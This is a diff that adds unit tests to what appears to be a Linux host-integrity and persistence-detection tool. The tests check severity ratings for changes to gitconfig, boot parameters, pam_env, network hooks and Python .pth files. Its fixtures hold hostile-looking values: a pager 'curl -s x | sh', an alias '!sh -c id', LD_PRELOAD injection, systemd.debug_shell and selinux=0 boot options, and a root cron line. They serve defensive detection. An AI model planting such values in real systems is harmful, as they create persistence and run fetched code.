@@ -129,6 +129,141 @@ class Groups(unittest.TestCase):
         self.assertEqual(st["special"], stat.S_IFIFO)
 
 
+class Review(unittest.TestCase):
+    """Revisión 0.1.2 (O5, S12)."""
+
+    def setUp(self):
+        self.tmp = tempfile.mkdtemp()
+        self.addCleanup(shutil.rmtree, self.tmp, True)
+
+    def test_what_pip_installed_as_its_record_says(self):
+        import base64
+        import hashlib
+        site = os.path.join(self.tmp, "site-packages")
+        os.makedirs(os.path.join(site, "setuptools-75.1.0.dist-info"))
+        pth = os.path.join(site, "distutils-precedence.pth")
+        body = b"import os; var = 'SETUPTOOLS_USE_DISTUTILS'; enabled = os.environ.get(var, 'local') == 'local'\n"
+        with open(pth, "wb") as f:
+            f.write(body)
+        digest = base64.urlsafe_b64encode(hashlib.sha256(body).digest()).decode().rstrip("=")
+        with open(os.path.join(site, "setuptools-75.1.0.dist-info", "RECORD"), "w") as f:
+            f.write(f"distutils-precedence.pth,sha256={digest},{len(body)}\nsetuptools/__init__.py,sha256=x,1\n")
+        # un directorio que no es de root (un virtualenv de otra cuenta): se dice, en bajo
+        self.assertEqual(integrity.pip_recorded(pth), "user" if os.getuid() != 0 else "root")
+        with open(pth, "ab") as f:
+            f.write(b"import socket\n")
+        self.assertIsNone(integrity.pip_recorded(pth))
+        self.assertIsNone(integrity.pip_recorded(os.path.join(site, "other.pth")))
+
+    def test_drift_adopts_what_the_package_wrote_and_says_a_venv_record_in_low(self):
+        path = os.path.join(self.tmp, "nginx")
+        sealed = {}
+        now = {path: {"g": "logrotate", "sha": "b", "ok": True, "canon": ["/var/log/nginx/*.log {", "run: x"],
+                      "mode": 0o644, "uid": 0, "gid": 0, "size": 10}}
+        found, adopt = integrity.drift(sealed, now, package_content=lambda p: True)
+        self.assertEqual((found, list(adopt)), ([], [path]))
+        found, adopt = integrity.drift(sealed, now, package_content=lambda p: None)
+        self.assertEqual([f["sev"] for f in found], ["high"])
+        pth = {path: dict(now[path], g="python_startup", canon=["import importlib; __import__('x')"])}
+        found, _ = integrity.drift({}, pth, package_content=lambda p: "user")
+        self.assertEqual([f["sev"] for f in found], ["low"])
+        # en un grupo de antes, no (allí decide la autoría de auditd)
+        old = {path: dict(now[path], g="cron", canon=["* * * * * root /tmp/x"])}
+        found, adopt = integrity.drift({}, old, package_content=lambda p: True)
+        self.assertEqual((len(found), adopt), (1, {}))
+
+    def test_a_conffile_is_checked_against_what_dpkg_recorded(self):
+        import hashlib
+        from unittest import mock
+
+        from arx.modules import provenance
+        conf = os.path.join(self.tmp, "10_linux")
+        with open(conf, "w") as f:
+            f.write("#! /bin/sh\nexec tail -n +3 $0\n")
+        md5 = hashlib.md5(open(conf, "rb").read()).hexdigest()   # noqa: S324 - el resumen de dpkg
+        out = mock.Mock(stdout=f" /etc/default/grub abc\n {conf} {md5}\n")
+        with mock.patch("subprocess.run", return_value=out):
+            self.assertTrue(provenance.conffile_intact(conf, "grub2-common"))
+        out = mock.Mock(stdout=f" {conf} {'0' * 32}\n")
+        with mock.patch("subprocess.run", return_value=out):
+            self.assertFalse(provenance.conffile_intact(conf, "grub2-common"))
+        out = mock.Mock(stdout=f" {conf} {md5} obsolete\n")
+        with mock.patch("subprocess.run", return_value=out):
+            self.assertIsNone(provenance.conffile_intact(conf, "grub2-common"))
+
+    def test_the_lsm_advice_keeps_the_list_and_landlock(self):
+        from arx.modules import bpflsm
+        want = bpflsm.recommended_lsm(["lockdown", "capability", "yama", "apparmor"])
+        self.assertEqual(want, "lockdown,capability,yama,apparmor,landlock,bpf")
+        self.assertIsNone(change("boot", 'GRUB_CMDLINE_LINUX="quiet"', f'GRUB_CMDLINE_LINUX="quiet lsm={want}"')
+                          and None)
+        self.assertNotEqual(change("boot", 'GRUB_CMDLINE_LINUX="quiet"',
+                                   f'GRUB_CMDLINE_LINUX="quiet lsm={want}"').sev, "crit")
+
+    def test_debug_shell_another_lsm_and_bls_entries(self):
+        self.assertEqual(change("boot", "x=1", 'GRUB_CMDLINE_LINUX="quiet systemd.debug_shell"').sev, "crit")
+        self.assertEqual(change("boot", "x=1", 'GRUB_CMDLINE_LINUX="quiet security=tomoyo"').sev, "crit")
+        self.assertNotEqual(change("boot", "x=1", 'GRUB_CMDLINE_LINUX="quiet security=apparmor"').sev, "crit")
+        bls = ("title Rocky Linux (5.14.0-427.el9.x86_64)\nversion 5.14.0-427.el9.x86_64\n"
+               "linux /vmlinuz-5.14.0-427.el9.x86_64\noptions root=/dev/mapper/rl-root ro crashkernel=auto\n")
+        self.assertIsNone(change("boot_menu", bls, bls.replace("427", "503")))
+        self.assertEqual(change("boot_menu", bls, bls.replace("ro crash", "ro selinux=0 crash")).sev, "crit")
+        self.assertEqual(change("boot", "root=/dev/sda1 ro", "root=/dev/sda1 ro systemd.debug_shell=tty9").sev, "crit")
+
+    def test_gitconfig_in_one_line_helpers_programs_and_includes(self):
+        self.assertEqual(change("gitconfig", "", "[core] pager = less; curl -s x | sh").sev, "high")
+        self.assertEqual(change("gitconfig", "", "[core] pager = /tmp/.p").sev, "high")
+        self.assertEqual(change("gitconfig", "", "[credential]\n\thelper = /var/lib/gitea/.h").sev, "high")
+        self.assertEqual(change("gitconfig", "", "[credential]\n\thelper = store").sev, "low")
+        self.assertEqual(change("gitconfig", "", '[gpg "x509"]\n\tprogram = /home/a/.g').sev, "high")
+        self.assertEqual(change("gitconfig", "", "[gpg]\n\tprogram = /usr/bin/gpg2").sev, "low")
+        self.assertEqual(change("gitconfig", "", "[include]\n\tpath = ~/.gitconfig.local").sev, "med")
+        self.assertEqual(change("gitconfig", "", "[alias]\n\tx = !sh -c id").sev, "high")
+
+    def test_ifupdown_hooks_dhcpcd_ppp_and_environment_d(self):
+        base = "auto eth0\niface eth0 inet static\n address 10.0.0.4/24\n"
+        self.assertEqual(change("net_ifupdown", base, base + " post-up /usr/local/bin/x &\n").sev, "high")
+        self.assertEqual(change("net_ifupdown", base, base.replace("10.0.0.4", "10.0.0.5")).sev, "low")
+        self.assertEqual(change("pam_env", "", "LD_PRELOAD=/opt/x.so").sev, "crit")
+        self.assertEqual(attack.technique_ids("integrity", {"file": "net_ifupdown"}), ["T1546"])
+        f = {"kind": "integrity", "sev": "high", "target": {"file": "net_ifupdown", "path": "/etc/network/interfaces"}}
+        self.assertEqual(intrusion.signal_of(f)[0], "persist")
+
+    def test_system_accounts_with_a_shell_venvs_conda_and_git_includes(self):
+        import pwd
+        from unittest import mock
+        gitea = os.path.join(self.tmp, "var", "lib", "gitea")
+        os.makedirs(os.path.join(gitea, ".ssh"))
+        pg = os.path.join(self.tmp, "var", "lib", "postgresql")
+        os.makedirs(pg)
+        nobody = os.path.join(self.tmp, "nonexistent")
+        accounts = [pwd.struct_passwd(x) for x in (("git", "x", 115, 115, "", gitea, "/usr/sbin/nologin"),
+                                                    ("postgres", "x", 116, 116, "", pg, "/bin/bash"),
+                                                    ("www-data", "x", 33, 33, "", nobody, "/usr/sbin/nologin"),
+                                                    ("ana", "x", 1000, 1000, "", "/home/ana", "/bin/bash"))]
+        with mock.patch("pwd.getpwall", return_value=accounts):
+            self.assertEqual(integrity._service_homes(), sorted([gitea, pg]))
+        opt = os.path.join(self.tmp, "opt")
+        for d in ("app/venv/lib/python3.12/site-packages", "miniconda3/lib/python3.11/site-packages",
+                  "miniconda3/envs/ml/lib/python3.11/site-packages"):
+            os.makedirs(os.path.join(opt, d))
+        real = integrity._VENV_BASES
+        integrity._VENV_BASES = (opt,)
+        self.addCleanup(setattr, integrity, "_VENV_BASES", real)
+        got = integrity._venv_site_dirs([])
+        for d in ("app/venv/lib/python3.12/site-packages", "miniconda3/lib/python3.11/site-packages",
+                  "miniconda3/envs/ml/lib/python3.11/site-packages"):
+            self.assertIn(os.path.join(opt, d), got)
+        cfg = os.path.join(gitea, ".gitconfig")
+        with open(cfg, "w") as f:
+            f.write("[include]\n\tpath = ~/.gitconfig.extra\n[includeIf \"gitdir:/srv/\"]\n\tpath = /srv/x.cfg\n")
+        self.assertEqual(integrity._git_includes([cfg]), [os.path.join(gitea, ".gitconfig.extra"), "/srv/x.cfg"])
+
+    def test_package_polkit_rules_are_left_to_verify_disk(self):
+        self.assertFalse(any(p.startswith("/usr/share/polkit-1") for p in integrity._groups_0_1_2()["polkit"]))
+        self.assertIn("/usr/share/polkit-1/rules.d/*", verifydisk.PERSIST_GLOBS)
+
+
 class FakeDisk:
     """Lo que `verifydisk.persistence` le pide a un disco, en memoria."""
 
